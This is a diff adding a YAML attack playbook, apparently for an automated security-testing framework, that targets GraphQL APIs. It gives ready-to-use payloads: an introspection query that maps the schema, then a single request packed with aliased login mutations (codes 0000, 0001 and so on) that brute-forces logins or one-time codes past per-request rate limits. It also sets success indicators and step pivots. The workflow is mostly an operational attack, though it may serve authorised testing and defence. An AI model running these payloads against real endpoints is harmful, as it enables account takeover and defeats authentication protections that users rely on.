@@ -1,0 +1,104 @@
+schema_version: "1.0.0"
+id: graphql-introspection-batching
+title: "GraphQL introspection + aliased batching brute force"
+summary: >
+  Where introspection is enabled, map the full schema, then abuse query aliasing
+  (many operations in one HTTP request) to bypass per-request rate limits on
+  sensitive mutations such as login or OTP verification.
+category: web-appsec
+tags: [graphql, api, rate-limit, enumeration]
+
+target:
+  kind: api
+  base_url_var: TARGET_URL
+
+surface:
+  description: Applies to a GraphQL endpoint that answers introspection and accepts aliased batches.
+  required_signals:
+    - api.graphql.endpoint.present
+    - api.graphql.introspection.enabled
+    - api.graphql.aliasing.allowed
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+    description: GraphQL endpoint, e.g. https://host/graphql.
+  - name: schema_sdl
+    type: string
+    description: Reconstructed schema (types, queries, mutations).
+  - name: target_mutation
+    type: string
+    description: The sensitive mutation to batch (e.g. login, verifyOtp).
+
+workflow_start: probe-introspection
+steps:
+  - id: probe-introspection
+    intent: Send the standard __schema introspection query and reconstruct the SDL.
+    impact: read_only
+    payloads:
+      - "POST {{TARGET_URL}}  body: {\"query\":\"{__schema{types{name fields{name}}}}\"}"
+    captures:
+      - name: schema_sdl
+        from: response.body.data.__schema
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "__schema|queryType|mutationType"
+        confidence: high
+    pivots:
+      on_success: [enumerate-mutations]
+      on_failure: [introspection-off]
+
+  - id: introspection-off
+    intent: >
+      Introspection disabled — fall back to field suggestion / known-query
+      wordlists. (Out of scope for v1; terminal here.)
+    impact: read_only
+
+  - id: enumerate-mutations
+    intent: Identify sensitive mutations (auth, OTP, password reset) from the SDL.
+    impact: read_only
+    consumes: [schema_sdl]
+    captures:
+      - name: target_mutation
+        from: derived
+    pivots:
+      on_completion: [batch-brute]
+
+  - id: batch-brute
+    intent: >
+      Submit one HTTP request containing many aliased copies of target_mutation
+      (e.g. 500 guesses) to defeat per-request throttling.
+    impact: noisy
+    consumes: [target_mutation]
+    payloads:
+      - 'POST {{TARGET_URL}}  body: {"query":"mutation{ a0:login(code:\"0000\"){ok} a1:login(code:\"0001\"){ok} ... }"}'
+    success_indicators:
+      - kind: http
+        match: "one alias returns ok:true / a token while the rest fail"
+        confidence: high
+      - kind: timing
+        threshold_ms: 2000
+        confidence: low
+        note: A single slow response processing hundreds of aliases corroborates batching worked.
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal — rate limit bypassed; a batched guess succeeded.
+    impact: read_only
+
+  - id: done-negative
+    intent: Terminal — batching blocked or limit enforced per-operation.
+    impact: read_only
+
+verified_against:
+  provenance: authored_unverified
+  date: "2026-12-05"
+  source: "https://portswigger.net/web-security/graphql"
+
+references:
+  - "https://portswigger.net/web-security/graphql"
+  - "OWASP API Security Top 10 — API4:2023 Unrestricted Resource Consumption"
